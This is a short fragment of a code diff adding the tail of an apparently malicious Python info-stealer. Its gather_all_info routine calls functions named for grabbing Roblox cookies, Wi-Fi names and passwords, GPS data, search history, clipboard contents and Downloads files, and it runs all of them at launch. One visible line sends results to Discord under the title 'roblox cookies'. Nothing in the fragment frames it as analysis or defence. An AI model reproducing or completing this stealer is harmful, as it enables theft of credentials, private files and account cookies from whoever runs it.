+            send_discord_message("no cookies found", title="roblox cookies")
+
+
+def gather_all_info():
+    retrieve_roblox_cookies()
+    general_system_info()
+    getgpsinfo()
+    cpu_ram_performance_info()
+    gpu_display_info()
+    get_wifi_nameandpassword()
+    storage_filesystem_info()
+    battery_power_info()
+    network_info()
+    security_info()
+    installed_software_info()
+    get_wallpaper()
+    bios_motherboard_tpm_info()
+    peripherals_info()
+    antivirus_firewall_info()
+    windows_system_info()
+    search_history()
+    grabclipboard()
+    log_all_files_in_downloads()
+    downloadsdigger(os.path.expanduser("~/Downloads"))
+
+if __name__ == "__main__":
+    main()
+    gather_all_info()
